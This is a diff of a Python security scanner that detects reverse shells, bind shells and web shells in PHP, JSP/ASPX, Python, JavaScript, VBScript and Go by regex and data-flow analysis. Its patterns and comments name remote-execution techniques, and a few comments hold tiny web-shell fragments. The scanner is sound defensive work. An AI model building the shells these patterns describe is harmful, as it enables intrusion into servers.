@@ -372,19 +519,43 @@ def _foreign(lang: str, text: str) -> Iterator[tuple[str, str, int]]:
         if run is not None:
             yield "web", "", run.start()
             return
+    if lang == "vbs":
+        found = re.search(r"(?i)MSWinsock\.Winsock", text)
+        if found is not None and re.search(r"(?i)\.Exec\b|\.Run\b", text):
+            yield "reverse", "", found.start()
+        return
     held = _LANGUAGES.get(lang)
-    if held is None:
+    if held is None or held.run.search(text) is None:
         return
-    found = held.connect.search(text)
-    if found is None or held.run.search(text) is None or held.join is not None and held.join.search(text) is None:
-        return
+    connects = list(held.connect.finditer(text))
+    if lang == "go":  # a listener on a network its own name says is a file of this machine
+        given: dict[str, list[str]] = {}
+        for found in _GO_GIVEN.finditer(text):
+            for name in re.findall(r"\w+", found.group(1)):
+                given.setdefault(name, []).append(found.group(2))
+        connects = [found for found in connects if (network := re.match(r"net\.Listen\s*\(\s*([a-zA-Z_]\w*)\s*,", found.group())) is None
+                    or not (values := given.get(network.group(1))) or not all(re.match(r"\"unix\w*\"", value) for value in values)]
+    if len(connects) > 8:  # the ones to real hosts first: only so many are followed
+        connects.sort(key=lambda each: at.address(_connected(lang, each, text)[1]) != at.REAL)
+    tied = _tied(held, text, connects) if connects else []
+    if tied:
+        given = [(*_connected(lang, each, text), each.start()) for each in tied]
+        worst = _worst(host for _kind, host, _start in given)
+        yield next(each for each in given if each[1] == worst)
+
+
+def _connected(lang: str, found: re.Match, text: str) -> tuple[str, str]:
+    """`(kind, host)` of a connection of a program."""
     host = _named(next((group for group in found.groups() if group), ""), text)
-    if lang in ("perl", "c", "swift") and not host:
-        name = re.search(r"inet_aton\s*\(\s*([^)]+)\)|inet_addr\s*\(\s*([^)]+)\)|inet_pton\s*\([^,]+,\s*([^,]+),|[\"']((?:\d{1,3}\.){3}\d{1,3})", text)
-        host = _named(next((group for group in name.groups() if group), ""), text) if name else ""
-    bound = re.search(r"net\.Listen|\baccept\s*\(|TCPServer", found.group()) is not None
-    host = host.strip("\"'")
-    yield ("bind" if bound else "reverse"), host.rpartition(":")[0] if re.fullmatch(r"[\w.-]+:\d+", host) else host, found.start()
+    bound = re.search(r"net\.Listen|\baccept\s*\(|TCPServer|TcpListener", found.group()) is not None
+    if lang in ("perl", "c", "swift") and not host and not bound:
+        names = re.finditer(r"inet_aton\s*\(\s*([^)]+)\)|inet_addr\s*\(\s*([^)]+)\)|inet_pton\s*\([^,]+,\s*([^,]+),|[\"']((?:\d{1,3}\.){3}\d{1,3})", text)
+        host = _worst(_named(next((group for group in name.groups() if group), ""), text) for name in itertools.islice(names, 50))
+    host = host.strip("&\"' ")
+    host = host.rpartition(":")[0] if re.fullmatch(r"[\w.-]*:\d+", host) else host
+    if bound:  # one that listens on this machine only is named, any other is open to everybody
+        return "bind", host if host and at.address(host) == at.LOCAL and host not in ("0.0.0.0", "0") and not host.isdigit() else ""
+    return "reverse", host
 
 
 # --- web shells ------------------------------------------------------------------------------------------------------------------
@@ -392,35 +563,114 @@ def _foreign(lang: str, text: str) -> Iterator[tuple[str, str, int]]:
 _PHP_INPUT = r"(?:\$_(?:GET|POST|REQUEST|COOKIE|FILES)\b|\$_SERVER\s*\[\s*[\"'](?:HTTP_|QUERY_STRING)|\$\{\s*[\"']_(?:GET|POST|REQUEST|COOKIE)|getallheaders\s*\(|apache_request_headers\s*\(|php://input|\$request\s*->\s*(?:(?:query|request|headers|cookies|attributes)\s*->\s*get|input|get|post|getParam)\s*\()"
 _PHP_CALL = r"\b(?:system|exec|shell_exec|passthru|popen|proc_open|pcntl_exec|eval|assert|create_function|call_user_func(?:_array)?|array_map|array_filter|usort)\s*\("
 _PHP_DIRECT = re.compile(rf"(?i)(?:{_PHP_CALL}(?P<args>[^;]{{0,300}}?)|`[^`]{{0,200}}?\$\{{?){_PHP_INPUT}|{_PHP_INPUT}\s*\[[^\]]*\]\s*\(\s*(?:@?\$_|\$)|"
-                         rf"preg_replace\s*\(\s*[\"'](.).*?\1\w*e\w*[\"']\s*,\s*{_PHP_INPUT}")
+                         rf"preg_replace\s*\(\s*[\"'](.)[^\n]{{0,200}}?\1\w{{0,8}}e\w{{0,8}}[\"']\s*,\s*{_PHP_INPUT}")
 _PHP_VARIABLE = re.compile(rf"(?i)(\$\w+)\s*=\s*(?P<value>[^;=][^;]{{0,200}}?{_PHP_INPUT}[^;]{{0,200}});")
 _PHP_SAFE = re.compile(r"(?i)escapeshellarg\s*\(|\bintval\s*\(|\(int\)|basename\s*\(|in_array\s*\(|count\s*\(|json_encode")
-_PHP_COMMENT = re.compile(r"/\*.*?\*/|(?m:^\s*(?://|#)[^\n]*)", re.DOTALL)
+_PHP_LINE_COMMENT = re.compile(r"(?m)^[ \t]*(?://|#)[^\n]*")
 
 
 def _blank(match: re.Match) -> str:
     return re.sub(r"[^\n]", " ", match.group())
 
 
-def _php_page(text: str) -> Iterator[tuple[str, str, int]]:
+def _without_comments(text: str, start: str, end: str, more: str = "") -> str:
+    """The text with its comments blank. A start without an end is no comment, and is not looked for again and again."""
+    last = text.rfind(end)
+    if last < 0:
+        return text
+    pattern = rf"{re.escape(start)}.*?{re.escape(end)}" + (f"|{more}" if more else "")
+    return re.sub(pattern, _blank, text[:last + len(end)], flags=re.DOTALL) + text[last + len(end):]
+
+
+_PHP_METHOD = re.compile(r"(?:->|::)\s*$")
+_PHP_DEFINED = re.compile(r"(?i)\bfunction\s+&?\s*(\w+)\s*\(")
+_PHP_IMPORTED = re.compile(r"(?i)\buse\s+(?:function\s+)?([^;]{1,500});")
+# a function whose name the page keeps as a text: `$m = "exec"; $x->$m($_GET["a"])`, `$x->run = "system"; ($x->run)($_GET["a"])`
+_PHP_BY_NAME = re.compile(rf"(?i)(?:->|::)\s*\{{?\s*(\$\w+)\s*\}}?\s*\([^;]{{0,300}}?{_PHP_INPUT}|\(\s*\$\w+\s*->\s*(\w+)\s*\)\s*\([^;]{{0,300}}?{_PHP_INPUT}")
+_PHP_NAMED = re.compile(r"(\$\w+|(?<=->)\w+)\s*=\s*[\"']")
+_PHP_TAKES_A_FUNCTION = re.compile(r"(?i)\s*(?:call_user_func(?:_array)?|array_map|array_filter|usort)\s*\(\s*(?:\$\w+\s*,\s*)?[\"']\\*(\w+)[\"']\s*[,)]")
+_PHP_HARMLESS = frozenset({"intval", "absint", "floatval", "strval", "boolval", "trim", "ltrim", "rtrim", "strtolower", "strtoupper", "mb_strtolower", "mb_strtoupper", "ucfirst", "ucwords", "strlen", "addslashes",
+                           "stripslashes", "wp_unslash", "strip_tags", "htmlspecialchars", "htmlentities", "esc_html", "esc_attr", "esc_url", "esc_url_raw", "esc_sql", "sanitize_text_field", "sanitize_key",
+                           "sanitize_email", "sanitize_title", "sanitize_file_name", "basename", "urlencode", "rawurlencode", "urldecode", "is_numeric", "is_string", "escapeshellarg", "json_decode", "nl2br"})
+
+
+def _is_method(code: str, start: int) -> bool:
+    """A function of an object or a class, `$x->exec(...)`, `Db::exec(...)`, which is not PHP's own: what it runs is not shown."""
+    return code[start] != "`" and _PHP_METHOD.search(code[max(0, start - 60):start]) is not None
+
+
+def _runs_nothing(code: str, start: int) -> bool:
+    """A function that is named and only changes a value, unless the page says what it is."""
+    named = _PHP_TAKES_A_FUNCTION.match(code, start)
+    return named is not None and named.group(1).lower() in _PHP_HARMLESS and named.group(1).lower() not in _php_functions(code)
+
+
+@functools.lru_cache(maxsize=2)
+def _php_functions(code: str) -> frozenset[str]:
+    """The names a page gives a function itself: `function trim(`, `use function a\\b as trim`."""
+    held = {found.group(1).lower() for found in _PHP_DEFINED.finditer(code)}
+    for found in _PHP_IMPORTED.finditer(code):
+        held.update(word.lower() for word in re.findall(r"\w+", found.group(1)))
+    return frozenset(held)
+
+
+_METHODS = 20  # lines of one page with a method of such a name; the next one says that there are more
+
+
+def _php_page(text: str, meter: Any = None, path: str | None = None) -> Iterator[tuple[str, str, int]]:
     if "<?" not in text and "$_" not in text and "$request" not in text:
         return
-    code = _PHP_COMMENT.sub(_blank, text)
-    for found in _PHP_DIRECT.finditer(code):
-        if not _PHP_SAFE.search(found.group()):
+    code = _PHP_LINE_COMMENT.sub(_blank, _without_comments(text, "/*", "*/"))
+    methods: set[int] = set()  # where the lines end whose method was given
+    ended = -1
+
+    def method_at(start: int) -> Iterator[tuple[str, str, int]]:
+        nonlocal ended
+        if start <= ended or len(methods) > _METHODS:
+            return  # another one of the same line, or past the bound that was said
+        ended = code.find("\n", start) % (len(code) + 1)  # the end of the text where no line ends behind it
+        if ended not in methods:
+            methods.add(ended)
+            yield "method" if len(methods) <= _METHODS else "methods", "", start
+
+    found, read = _PHP_DIRECT.search(code), 0
+    while found is not None:
+        if meter is not None:
+            meter.tick(found.end() - read, path)
+        read = found.start()
+        method = _is_method(code, found.start())
+        harmless = method or _runs_nothing(code, found.start())
+        if method and not _PHP_SAFE.search(found.group()):
+            yield from method_at(found.start())
+        elif not harmless and not _PHP_SAFE.search(found.group()):
             yield "web", "", found.start()
             return
-    moved = re.search(r"move_uploaded_file\s*\([^,]+,\s*(\$\w+)", code)
+        found = _PHP_DIRECT.search(code, code.index("(", found.start()) + 1 if harmless else found.end())  # what such a call holds is read too
+    texts = {found.group(1) for found in _PHP_NAMED.finditer(code)} if "->" in code or "::" in code else set()
+    for found in _metered(_PHP_BY_NAME.finditer(code), meter, path) if texts else ():
+        if (found.group(1) or found.group(2)) in texts:
+            yield "web", "", found.start()
+            return
+    moved = re.search(r"move_uploaded_file\s*\([^,]{1,300},\s*(\$\w+)", code)
     if moved is not None and (shown := re.search(rf"\b(?:include|require)(?:_once)?\s*\(?\s*{re.escape(moved.group(1))}\b", code[moved.end():])) is not None:
         yield "web", "", moved.end() + shown.start()  # what somebody uploads is run
         return
-    names = {found.group(1): found.start() for found in _PHP_VARIABLE.finditer(code) if not _PHP_SAFE.search(found.group("value"))}
-    for name, start in names.items():
-        used = re.search(rf"(?i)(?:{_PHP_CALL}\s*(?:@?(?:base64_decode|str_rot13|gzinflate|trim|urldecode|stripslashes)\s*\(\s*)*[\"']?{re.escape(name)}\b(?!\s*\[?[\"']?\w*[\"']?\]?\s*\.(?!\s*[\"'];[\"']))|"
-                         rf"`\s*{re.escape(name)}\b|{re.escape(name)}\s*\(\s*\$)", code[start:])
-        if used is not None:
-            yield "web", "", start + used.start()
+    names: dict[str, int] = {}  # where each variable is first given what a visitor sends
+    for found in _metered(_PHP_VARIABLE.finditer(code), meter, path):
+        if not _PHP_SAFE.search(found.group("value")):
+            names.setdefault(found.group(1).lower(), found.start())
+    ended = -1
+    for used in _metered(_PHP_USED.finditer(code), meter, path) if names else ():
+        start = names.get((used.group("given") or used.group("quoted") or used.group("called")).lower())
+        if start is not None and start < used.start() and _is_method(code, used.start()):
+            yield from method_at(used.start())
+        elif start is not None and start < used.start() and not _runs_nothing(code, used.start()):
+            yield "web", "", used.start()
             return
+
+
+_PHP_USED = re.compile(rf"(?i)(?:{_PHP_CALL}\s*(?:@?(?:base64_decode|str_rot13|gzinflate|trim|urldecode|stripslashes)\s*\(\s*)*[\"']?(?P<given>\$\w+)\b(?!\s*\[?[\"']?\w*[\"']?\]?\s*\.(?!\s*[\"'];[\"']))|"
+                       r"`\s*(?P<quoted>\$\w+)\b|(?P<called>\$\w+)\s*\(\s*\$)")
 
 
 _JSP_RUN = re.compile(r"(?:getRuntime\s*\(\s*\)\s*\.\s*exec|new\s+ProcessBuilder)\s*\(")
@@ -430,7 +680,7 @@ _ASPX_INPUT = re.compile(r"(?i)Request\s*(?:\.\s*(?:Item|Form|QueryString|Header
 
 
 def _server_page(lang: str, text: str) -> Iterator[tuple[str, str, int]]:
-    code = re.sub(r"<%--.*?--%>|/\*.*?\*/", _blank, text, flags=re.DOTALL)
+    code = _without_comments(_without_comments(text, "<%--", "--%>"), "/*", "*/")
     run, given = (_JSP_RUN, _JSP_INPUT) if lang == "jsp" else (_ASPX_RUN, _ASPX_INPUT)
     found = run.search(code)
     if found is not None and given.search(code) is not None:
@@ -521,6 +771,12 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
         return found.group(1) if found else f"${raw}"
 
     ends: list[tuple[str, str, int]] = []
+    owners: list[str] = []  # the name of the connection of each end
+
+    def end(kind: str, host: str, node: Any) -> None:
+        ends.append((kind, host, node.start_point[0]))
+        owners.append(_owner(node))
+
     for name, node in calls:
         last, given = name.rpartition(".")[2], _arguments(node)
         if last in _PY_CONNECT and given:
@@ -528,25 +784,24 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
             if first.type == "identifier" and textread.text(first) in assigned:
                 first = assigned[textread.text(first)]
             if first.type == "tuple" and len(first.named_children) == 2:
-                ends.append(("reverse", value(first.named_children[0]), node.start_point[0]))
+                end("reverse", value(first.named_children[0]), node)
             elif last in ("open_connection", "create_connection") and len(given) > 1:
-                ends.append(("reverse", value(first), node.start_point[0]))
+                end("reverse", value(first), node)
             elif first.type == "tuple" or "socket" in " ".join(aliases.values()) or name.startswith("."):
-                ends.append(("reverse", f"${textread.text(first)}", node.start_point[0]))
+                end("reverse", f"${textread.text(first)}", node)
         elif last == "bind" and given and given[0].type == "tuple" and given[0].named_children:
             host = value(given[0].named_children[0])
             if at.address(host) != at.LOCAL or host in ("", "0.0.0.0", "::"):
-                ends.append(("bind", "", node.start_point[0]))
+                end("bind", "", node)
         elif last in ("start_server",) and len(given) > 1:
             host = value(given[1])
             if host in ("", "0.0.0.0", "::"):
-                ends.append(("bind", "", node.start_point[0]))
+                end("bind", "", node)
         elif name.endswith("telnetlib.Telnet") and given:
-            ends.append(("reverse", value(given[0]), node.start_point[0]))
+            end("reverse", value(given[0]), node)
 
     # What came over the connection, through the names it is given to. A command counts when the whole of it came from there: a
     # program that puts a value it was sent into a command of its own may have a fault, but it gives nobody a shell.
-    socket_file = "socket" in textread.text(root)
     held: set[tuple[int, str]] = set()  # `(function the name lives in, name)`; 0 is the module, and an attribute of `self`
     homes: dict[int, tuple[int, ...]] = {}
 
@@ -569,6 +824,36 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
     def keep(node: Any, name: str) -> None:
         held.add((0 if "." in name else home(node)[0], name))
 
+    functions = {textread.text(node.child_by_field_name("name")): node for node in textparse.walk(root) if node.type == "function_definition"}
+    connected: dict[str, set[int]] = {}  # a name -> the ends its value goes back to
+    for index, owner in enumerate(owners):
+        if owner:
+            connected.setdefault(owner, set()).add(index)
+
+    def goes_back(node: Any) -> set[int]:
+        """The connections an expression names."""
+        if not connected or node.end_byte - node.start_byte > 400:
+            return set()
+        return {index for name in _PY_NAME.findall(textread.text(node)) for part in _owners(name) for index in connected.get(part, ())}
+
+    returned = [(name, node) for name, function in functions.items() for node in textparse.walk(function) if node.type == "return_statement"] if connected else []
+    passed = [(given, parameter) for name, node in calls if (function := functions.get(name.rpartition(".")[2])) is not None
+              for given, parameter in zip(_arguments(node), _parameters(function), strict=False)] if connected else []
+    for _round in range(4 if connected else 0):
+        size = sum(map(len, connected.values()))
+        for left, right in pairs:
+            if len(left) < 100 and (held_by := goes_back(right)):
+                for part in left.split(","):
+                    connected.setdefault(part.strip(" ()*"), set()).update(held_by)
+        for given, parameter in passed:
+            if held_by := goes_back(given):
+                connected.setdefault(parameter, set()).update(held_by)
+        for name, given in returned:  # `return s`: the name of the function stands for its connection
+            if held_by := goes_back(given):
+                connected.setdefault(name, set()).update(held_by)
+        if sum(map(len, connected.values())) == size:
+            break
+
     def whole(node: Any, words: re.Pattern | None, depth: int = 0) -> bool:
         if node is None or depth > 12:
             return False
@@ -577,7 +862,7 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
             return True
         deeper = depth + 1
         if kind == "attribute":
-            return whole(node.child_by_field_name("object"), words, deeper) and textread.text(node.child_by_field_name("attribute")) in ("text", "body", "data", "query", "path", "content")
+            return whole(node.child_by_field_name("object"), words, deeper) and textread.text(node.child_by_field_name("attribute")) in ("text", "body", "data", "query", "path", "content", "cmd", "command", "code", "script", "shell")
         if kind in ("parenthesized_expression", "await", "boolean_operator", "conditional_expression"):
             return any(whole(kid, words, deeper) for kid in node.named_children)
         if kind == "subscript":
@@ -593,13 +878,13 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
                 method = textread.text(function.child_by_field_name("attribute"))
                 if words is None and method in _PY_RECEIVES and "stdin" not in textread.text(function):
                     return True
+                if words is None and method == "read" and goes_back(function.child_by_field_name("object")):
+                    return True
                 if method in _PY_KEEPS and whole(function.child_by_field_name("object"), words, deeper):
                     return True
             name = textread.py_dotted(function, aliases) or ""
             return name in _PY_PASSES and bool(given) and whole(given[0], words, deeper)
         return False
-
-    functions = {textread.text(node.child_by_field_name("name")): node for node in textparse.walk(root) if node.type == "function_definition"}
 
     def is_command(node: Any, words: re.Pattern | None, line: bool) -> bool:
         if node.type == "identifier" and textread.text(node) in assigned and not is_held(node, textread.text(node)):
@@ -611,11 +896,15 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
             return bool(kids) and all(whole(kid.named_children[0] if kid.type == "list_splat" else kid, words) for kid in kids)
         return whole(node, words) if line or node.type != "string" else False
 
+    ran: list[Any] = []  # the call that runs what was received
+
     def flows(words: re.Pattern | None) -> int | None:
         held.clear()
         if words is not None:
             for name, right in framed:
                 keep(right, name)
+            for function in functions.values():  # what a web framework hands to a function it calls for an address
+                held.update((function.id, name) for name in _of_request(function))
         for _round in range(5):
             before = len(held)
             for left, right in pairs:
@@ -626,9 +915,7 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
                 function = functions.get(name.rpartition(".")[2])
                 if function is None:
                     continue
-                names = [re.split(r"[:=]", textread.text(kid))[0].strip() for kid in function.child_by_field_name("parameters").named_children]
-                names = names[1:] if names[:1] == ["self"] else names
-                for given, parameter in zip(_arguments(node), names, strict=False):
+                for given, parameter in zip(_arguments(node), _parameters(function), strict=False):
                     if whole(given, words):
                         held.add((function.id, parameter))
             if len(held) == before:
@@ -639,6 +926,7 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
                 line = name in _PY_SHELL_LINE or any(re.fullmatch(r"shell\s*=\s*True", textread.text(kid)) for kid in given)
                 if is_command(given[0], words, line) or name in ("asyncio.create_subprocess_exec",) and _is_shell(value(given[0])) and any(
                         whole(kid, words) for kid in given[1:]):
+                    ran.append(node)
                     return node.start_point[0]
         return None
 
@@ -653,39 +941,87 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
             if _is_shell(program):
                 interpreters.append((name, node))
     if ends:
-        kind, host, row = next((end for end in ends if end[0] == "reverse"), ends[0])
-        joined = any(name.rpartition(".")[2] in ("dup2", "dup") and "fileno" in textread.text(node) or name.rpartition(".")[2] == "dup2" and socket_file
-                     for name, node in calls)
-        over = any(re.search(r"std(?:in|out)\s*=\s*(?!subprocess|PIPE|sp\.|None)[\w.]+", textread.text(node)) and "PIPE" not in textread.text(node)
-                   for _name, node in interpreters)
-        if interpreters and (joined or over):
-            yield kind, host, row
-            return
-        run = flows(None)
-        if run is not None:
-            yield kind, host, run
-            return
-        if interpreters and any(name.rpartition(".")[2] in ("sendall", "send") for name, _node in calls) and any(
-                name.rpartition(".")[2] == "recv" for name, _node in calls) and re.search(r"\.stdin\.write", textread.text(root)):
-            yield kind, host, row
+        # the shell whose descriptors, input or output are the connection
+        tied: set[int] = set()
+        for name, node in calls if interpreters else ():
+            if name.rpartition(".")[2] in ("dup2", "dup"):
+                tied |= {index for given in _arguments(node) for index in goes_back(given)}
+        for _name, node in interpreters:
+            for given in node.child_by_field_name("arguments").named_children:
+                if given.type == "keyword_argument" and re.fullmatch(r"std(?:in|out|err)", textread.text(given.child_by_field_name("name"))):
+                    tied |= goes_back(given.child_by_field_name("value"))
+        run = flows(None) if not tied else None
+        if not tied and run is None and interpreters and any(
+                name.endswith("stdin.write") and _arguments(node) and whole(_arguments(node)[0], None) for name, node in calls):
+            run = -1  # what is received is written into a shell that is open
+        if tied or run is not None:
+            among = [ends[index] for index in sorted(tied)] or [each for each in ends if each[0] == "reverse"] or ends
+            worst = _worst(host for _kind, host, _row in among)
+            kind, host, row = next(each for each in among if each[1] == worst)
+            yield kind, host, row if run in (None, -1) else run
             return
     run = flows(_PY_REQUEST)
     if run is not None:
         yield "web", "", run
 
 
+_PY_NAME = re.compile(r"[A-Za-z_][\w.]*")
+_ROUTE = re.compile(r"\.\s*(?:get|post|put|patch|delete|head|options|api_route|route|websocket)\s*\(")
+
+
+def _owner(call: Any) -> str:
+    """The name of the connection a call opens: `s` in `s.connect(...)` and in `s = socket.create_connection(...)`."""
+    function = call.child_by_field_name("function")
+    if function.type == "attribute" and textread.text(function.child_by_field_name("attribute")) in ("connect", "connect_ex", "bind"):
+        return textread.text(function.child_by_field_name("object"))
+    above = call.parent
+    while above is not None and above.type in ("await", "parenthesized_expression", "call", "argument_list", "attribute"):
+        above = above.parent
+    if above is not None and above.type in ("assignment", "named_expression"):
+        return textread.text(above.child_by_field_name("left") or above.child_by_field_name("name")).split(",")[0].strip(" ()")
+    if above is not None and above.type in ("as_pattern", "with_item"):
+        return textread.text(above).rpartition(" as ")[2].strip(" ()")
+    return ""
+
+
+def _owners(name: str) -> Iterator[str]:
+    """`self.sock.fileno` names `self.sock.fileno`, `self.sock` and `self`."""
+    while name:
+        yield name
+        name = name.rpartition(".")[0]
+
+
+def _parameters(function: Any) -> list[str]:
+    names = [re.split(r"[:=]", textread.text(kid))[0].strip() for kid in function.child_by_field_name("parameters").named_children]
+    return names[1:] if names[:1] in (["self"], ["cls"]) else names
+
+
+def _of_request(function: Any) -> Iterator[str]:
+    """The parameters of a function that a web framework fills from the address or the body of a request (FastAPI, a Flask route)."""
+    above = function.parent
+    if above is None or above.type != "decorated_definition":
+        return
+    routes = [textread.text(kid) for kid in above.children if kid.type == "decorator" and _ROUTE.search(textread.text(kid)) is not None]
+    if routes:
+        for kid in function.child_by_field_name("parameters").named_children:
+            raw = textread.text(kid)
+            name = re.split(r"[:=]", raw)[0].strip()
+            if not re.search(r":\s*(?:int|float|bool|UUID|date\w*)\b|\bDepends\(|\bBackgroundTasks\b", raw) and name not in ("self", "request", "req", "db", "session", "response"):
+                yield name
+
+
 # --- JavaScript ------------------------------------------------------------------------------------------------------------------
 
-_JS_CONNECT = re.compile(r"(?:\bnet|\btls|require\(\s*[\"'`](?:node:)?(?:net|tls)[\"'`]\s*\))\s*\.\s*(?:connect|createConnection)\s*\(\s*(.{0,200})|"
-                         r"\.\s*connect\s*\(\s*(.{0,200})", re.DOTALL)
+_JS_CONNECT = re.compile(r"(?:\bnet|\btls|require\(\s*[\"'`](?:node:)?(?:net|tls)[\"'`]\s*\))\s*\.\s*(?:connect|createConnection)\s*\(\s*(?=(.{0,200}))|"
+                         r"\.\s*connect\s*\(\s*(?=(.{0,200}))", re.DOTALL)
 _JS_NET = re.compile(r"[\"'`](?:node:)?(?:net|tls)[\"'`]|\bnet\.|process\.binding")
 _JS_SPAWN = re.compile(rf"\b(?:spawn|exec|execFile|execSync|spawnSync|fork)\s*\(\s*(?:{_SH}|process\.platform|process\.env\.(?:SHELL|COMSPEC)|\w+\s*[,)])")
 _JS_SOCKET = re.compile(r"(\w+)\s*=\s*(?:await\s+)?(?:new\s+)?(?:\w+\.|require\([^)]*\)\s*\.\s*)?(?:Socket|TLSSocket|connect|createConnection)\s*\(|"
                         r"createServer\s*\(\s*(?:\{[^}]*\}\s*,\s*)?(?:async\s*)?(?:function\s*\w*\s*)?\(?\s*(\w+)")
-_JS_DATA = re.compile(r"\.on\s*\(\s*[\"'`](?:data|message|line)[\"'`]\s*,\s*(?:async\s*)?(?:function\s*\w*\s*)?\(?\s*(\w+)")
+_JS_DATA = re.compile(r"(?:\.(?:on|once|addEventListener)\s*\(\s*[\"'`](?:data|message|line)[\"'`]\s*,|\.onmessage\s*=)\s*(?:async\s*)?(?:function\s*\w*\s*)?\(?\s*\{?\s*(\w+)")
 _JS_WEB = re.compile(r"(?:(?<![.\w])|\b(?:child_process|childProcess|cp)\.)(?:exec|execSync|eval)\s*\(\s*(?:String\()?(?:`\$\{)?\s*(?:\w*[rR]eq(?:uest)?|ctx)\s*\.\s*(?:query|body|params|headers|cookies)\b(?![^)`]*`\s*[^,)\s])")
 _JS_WEB_NAMED = re.compile(r"(?:const|let|var)\s+(?:\{\s*(\w+)[^}]*\}|(\w+))\s*=\s*(?:\w*[rR]eq(?:uest)?|ctx)\s*\.\s*(?:query|body|params|headers|cookies)\b")
-_JS_COMMENT = re.compile(r"/\*.*?\*/|(?<![:\"'`\w/])//[^\n]*", re.DOTALL)
+_JS_LINE_COMMENT = re.compile(r"(?<![:\"'`\w/])//[^\n]*")
 
 
 # a server or a client of web sockets, and a text put together from the pieces of a request
@@ -694,27 +1030,37 @@ _JS_CALLER = re.compile(r"\bnew\s+WebSocket\s*\(\s*([^,)]+)")
 _JS_PIECES = re.compile(r"\.on\s*\(\s*[\"'`]data[\"'`]\s*,\s*(?:async\s*)?(?:function\s*\w*\s*)?\(?\s*(\w+)\s*\)?\s*(?:=>)?\s*[({]?\s*(\w+)\s*\+=\s*(?:String\(\s*)?\1\b")
 
 
+# a command made of one name and nothing else: `exec(line)`, `exec(line.toString().trim())`, `spawn("sh", ["-c", line])`
+_JS_GIVEN = r"(?:String\(|`\$\{)?\s*(\w+)(?:\.data)?(?:\.toString\([^)]*\)|\.trim\(\))*\s*"
+_JS_RUNS = re.compile(rf"(?:(?<![.\w])|\b(?:child_process|childProcess|cp)\.|child_process[\"'`]\s*\)\.)(?:exec|execSync|eval)\s*\(\s*{_JS_GIVEN}[,)}}]|"
+                      rf"\bspawn(?:Sync)?\s*\(\s*(?:{_SH})[\"'`]\s*,\s*\[\s*[\"'`][-/]\w+[\"'`]\s*,\s*{_JS_GIVEN}")
+_JS_RENAMED = re.compile(r"(?:const|let|var)\s+(\w+)\s*=\s*(?:String\()?(\w+)\b")
+
+
 def _js_runs(name: str, code: str) -> bool:
     """Whether the text a handler is given is run as a command."""
-    given = rf"(?:String\(|`\$\{{)?\s*{re.escape(name)}(?:\.toString\([^)]*\)|\.trim\(\))*\s*[,)}}]"
-    named = re.search(rf"(?:const|let|var)\s+(\w+)\s*=\s*(?:String\()?{re.escape(name)}\b[^;\n]*", code)
-    held = [given] + ([rf"(?:`\$\{{)?\s*{re.escape(named.group(1))}(?:\.trim\(\))?\s*[,)}}]"] if named else [])
-    return any(re.search(rf"(?:(?<![.\w])|\b(?:child_process|childProcess|cp)\.|child_process[\"'`]\s*\)\.)(?:exec|execSync|eval)\s*\(\s*{one}|"
-                         rf"\bspawn(?:Sync)?\s*\(\s*(?:{_SH})[\"'`]\s*,\s*\[\s*[\"'`][-/]\w+[\"'`]\s*,\s*{one.replace('[,)}}]', '')}", code) for one in held)
+    ran = {one or other for one, other in _JS_RUNS.findall(code)}
+    return name in ran or bool(ran) and any(given == name and new in ran for new, given in _JS_RENAMED.findall(code))
 
 
-def _javascript(text: str) -> Iterator[tuple[str, str, int]]:
+def _javascript(text: str, meter: Any = None, path: str | None = None) -> Iterator[tuple[str, str, int]]:
     """`(kind, host, offset)` of a JavaScript program."""
-    code = _JS_COMMENT.sub(_blank, text)
+    code = _JS_LINE_COMMENT.sub(_blank, _without_comments(text, "/*", "*/"))
     if _JS_NET.search(code):
         spawned = _JS_SPAWN.search(code)
-        sockets = "|".join({re.escape(name) for found in _JS_SOCKET.finditer(code) for name in found.groups() if name} | {"this"})
-        joined = spawned is not None and re.search(
-            rf"\b(?:{sockets})\s*\.\s*pipe\s*\(\s*[\w.]+\.stdin\b|\.(?:stdout|stderr)\s*\.\s*pipe\s*\(\s*(?:{sockets})\b|stdio\s*:\s*\[\s*(?:{sockets})\b", code) is not None
-        handled = any(_js_runs(data.group(1), code[data.end():data.end() + 1500]) for data in _JS_DATA.finditer(code))
+        sockets = {name for found in _JS_SOCKET.finditer(code) for name in found.groups() if name} | {"this"}
+        joined = {next(filter(None, found.groups())) for found in _JS_JOINED.finditer(code)} & sockets if spawned is not None else set()
+        handled = {data.group(1) for data in _metered(_JS_DATA.finditer(code), meter, path, 1500) if _js_runs(data.group(1), code[data.end():data.end() + 1500])}
         if joined or handled:
-            for connect in _JS_CONNECT.finditer(code):
-                yield "reverse", _js_host(next(group for group in connect.groups() if group is not None), code), connect.start()
+            ends = []
+            for connect in itertools.islice(_JS_CONNECT.finditer(code), 200):
+                before = re.search(r"(\w+)\s*=\s*(?:await\s+)?$|(\w+)$", code[max(0, connect.start() - 80):connect.start()])
+                name = next(filter(None, before.groups()), "") if before is not None else ""
+                ends.append((name in joined, _js_host(next(group for group in connect.groups() if group is not None), code), connect.start()))
+            ends = [end for end in ends if end[0]] or ends
+            if ends:
+                worst = _worst(host for _own, host, _start in ends)
+                yield "reverse", worst, next(start for _own, host, start in ends if host == worst)
                 return
             served = re.search(r"createServer\s*\(", code)
             if served is not None and not re.search(r"listen\s*\([^)]*(?:127\.0\.0\.1|localhost)", code):
@@ -724,9 +1070,9 @@ def _javascript(text: str) -> Iterator[tuple[str, str, int]]:
     if web is None and (named := _JS_WEB_NAMED.search(code)) is not None:
         web = named if _js_runs(named.group(1) or named.group(2), code[named.end():named.end() + 1500]) else None
     if web is None and re.search(r"[\"'`](?:node:)?https?[\"'`]", code):
-        web = next((pieces for pieces in _JS_PIECES.finditer(code) if _js_runs(pieces.group(2), code[pieces.end():pieces.end() + 1500])), None)
+        web = next((pieces for pieces in _metered(_JS_PIECES.finditer(code), meter, path, 1500) if _js_runs(pieces.group(2), code[pieces.end():pieces.end() + 1500])), None)
     if web is None and _JS_WEBSOCKET.search(code):
-        given = next((data for data in _JS_DATA.finditer(code) if _js_runs(data.group(1), code[data.end():data.end() + 1500])), None)
